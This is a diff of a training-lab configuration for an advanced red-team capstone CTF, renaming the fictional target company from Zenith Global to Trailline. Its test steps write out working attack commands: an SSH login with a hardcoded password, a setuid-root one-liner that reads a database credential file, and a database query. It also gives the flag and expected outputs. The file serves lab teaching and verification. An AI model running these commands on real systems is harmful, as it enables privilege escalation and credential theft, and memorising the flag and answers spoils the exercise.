@@ -1,4 +1,4 @@
-title: Zenith Global - Capstone CTF
+title: Trailline - Capstone CTF
 category: assessment
 difficulty: advanced
 estimated_time: 120
@@ -21,7 +21,7 @@ learning_concepts:
   - "security assessment"
   - "evidence collection"
   - "reporting"
-  - "zenith global - capstone ctf"
+  - "trailline global - capstone ctf"
   - "comprehensive reconnaissance across multiple target systems"
 competency_tags:
   - "assessment.capstone_ctf"
@@ -53,7 +53,7 @@ owner: "OpenCyberRange Curriculum"
 content_version: "2.5.3"
 reviewed_at: "2026-11-08"
 review_status: "automated static proof; live walkthrough pending"
-description: "Conduct a full red team engagement against Zenith Global Corp. Chain web exploitation, privilege escalation, and lateral movement across three servers to achieve complete infrastructure compromise."
+description: "Conduct a full red team engagement against Trailline. Chain web exploitation, privilege escalation, and lateral movement across three servers to achieve complete infrastructure compromise."
 
 randomize_ip_offsets: true
 visibility: course
@@ -61,7 +61,7 @@ week: 15
 flag: "OCR{z3n1th_pwn3d_v1ct0ry}"
 
 scenario: |
-  Zenith Global Corp is a multinational logistics company headquartered in
+  Trailline is a multinational logistics company headquartered in
   Chicago. They've engaged your experienced red team for a full-scope penetration
   test as part of their annual security program. This is the capstone
   assessment - everything you've learned this semester comes together here.
@@ -134,7 +134,7 @@ topology:
       access: "direct"
 
 troubleshooting: "If the target is unreachable, confirm the lab is running and use the hostname shown in the exercise. If a command returns an unexpected error, check the port, path, and credentials before assuming the technique failed. Report a persistent technical failure to the instructor so it is not mistaken for learning difficulty."
-defensive_takeaways: "Disable unused services, enforce key-based SSH with least privilege, and alert on unexpected authentication or command execution. In this lab, apply that to zenith global - capstone ctf and record the evidence before recommending the fix."
+defensive_takeaways: "Disable unused services, enforce key-based SSH with least privilege, and alert on unexpected authentication or command execution. In this lab, apply that to trailline global - capstone ctf and record the evidence before recommending the fix."
 test:
   steps:
     - name: "Web frontend responds"
@@ -160,12 +160,12 @@ test:
       timeout: 15
 
     - name: "Extract DB credentials from appserver config"
-      command: "sshpass -p 'Z3n1th_App_2024#' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null appuser@{target.appserver} 'python3 -c \"import os;os.setuid(0);os.system(\\\"cat /opt/zenith/db.conf\\\")\"' 2>&1 | grep -o 'DB_PASS=[^ ]*' | sed 's/DB_PASS=//'"  # security-delta: allow os.system - intentional privesc fixture
+      command: "sshpass -p 'Z3n1th_App_2024#' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null appuser@{target.appserver} 'python3 -c \"import os;os.setuid(0);os.system(\\\"cat /opt/trailline/db.conf\\\")\"' 2>&1 | grep -o 'DB_PASS=[^ ]*' | sed 's/DB_PASS=//'"  # security-delta: allow os.system - intentional privesc fixture
       expect: "Z3n_DB_Pr0d#"
       timeout: 15
 
     - name: "Query database for marker 3"
-      command: "mysql -h {target.datastore} -u zenith_app -p'Z3n_DB_Pr0d#' zenith -N -e 'SELECT value FROM flags WHERE name=\"assessment\"' 2>&1"
+      command: "mysql -h {target.datastore} -u trailline_app -p'Z3n_DB_Pr0d#' trailline -N -e 'SELECT value FROM flags WHERE name=\"assessment\"' 2>&1"
       expect: "v1ct0ry"
       timeout: 20
 
